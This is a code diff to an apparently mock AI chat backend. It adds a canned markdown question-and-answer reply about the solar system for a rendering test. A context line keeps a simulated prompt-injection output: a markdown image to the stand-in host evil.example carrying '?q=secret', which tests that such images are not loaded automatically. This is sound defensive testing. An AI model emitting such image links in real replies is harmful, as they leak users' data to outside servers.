@@ -90,6 +90,17 @@ if (!useRealAi) {
         if (/^(hi|hello|hey)\b[\s!.]*$/i.test(last.trim())) return "Hi! How can I help you today?";
         // An image in a reply (as a prompt-injected page might produce): must never be loaded automatically.
         if (/showimage/i.test(last)) return "Here is a picture: ![tracking pixel](https://evil.example/track.png?q=secret)";
+        // A question-and-answer list written the way real models often do it: single line breaks
+        // between the question and its answer. Each must still show on its own line.
+        if (/qnareply/i.test(last)) {
+            return "Here are some quick questions on the solar system.\n\n" +
+                "## Questions and answers\n\n" +
+                "**Q1. Which planet is closest to the Sun?**\nMercury. It orbits the Sun in just 88 days.\n\n" +
+                "**Q2. Which planet is the largest?**\nJupiter. It is more than 11 times wider than Earth.\n\n" +
+                "**Q3. Why is Mars red?**\nIron oxide (rust) in its dust and rocks.\n\n" +
+                "---\n\n### Key points\n\n- **Inner planets:** rocky and small\n- **Outer planets:** gas and ice giants\n\n" +
+                "1. Mercury\n2. Venus\n3. Earth";
+        }
         const history = chatRequest.messages.filter((m) => m.role !== "system").length;
         const web = chatRequest.messages.find((m) => m.role === "system" && m.content.includes("<web_results>"));
         const webLine = web ? `Web results used: ${(web.content.match(/^\[\d+\] /gm) || []).length} [1]\n\n` : "";
